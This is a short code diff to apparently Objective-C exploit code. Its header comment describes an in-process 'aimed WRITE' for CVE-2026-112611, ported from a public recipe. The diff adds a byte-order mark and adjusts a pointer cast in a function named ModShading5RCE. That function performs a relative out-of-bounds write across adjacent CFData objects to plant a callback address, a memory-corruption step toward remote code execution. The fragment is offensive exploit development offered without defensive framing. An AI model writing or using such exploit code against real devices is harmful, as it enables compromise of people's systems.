@@ -1,4 +1,4 @@
-// ---------------------------------------------------------------------------
+﻿// ---------------------------------------------------------------------------
 // CVE-2026-112611 - in-process aimed WRITE, ported from the public recipe
 // (natsuk1 / Rust505 / SKVLENT "entry_v545_mmap_force.c" + marksvia's measured
 // store semantics).  No daemon, no entitlement, no device-side kludges:
@@ -441,7 +441,7 @@ static NSString *ModShading5RCE(void) {
 
     // relative write: d0's byte view now spans d1's header
     int64_t delta = (int64_t)d1_addr - (int64_t)d0_bytes;
-    uint8_t *target_ptr = d0_bytes + delta + bytes_off;
+    uint8_t *target_ptr = (uint8_t *)(uintptr_t)(d0_bytes + delta + bytes_off);
     uint64_t slot = (uint64_t)(uintptr_t)&g_rce_cb;
     memcpy(target_ptr, &slot, 8);
     if ((uintptr_t)CFDataGetBytePtr(d1) != (uintptr_t)&g_rce_cb) {
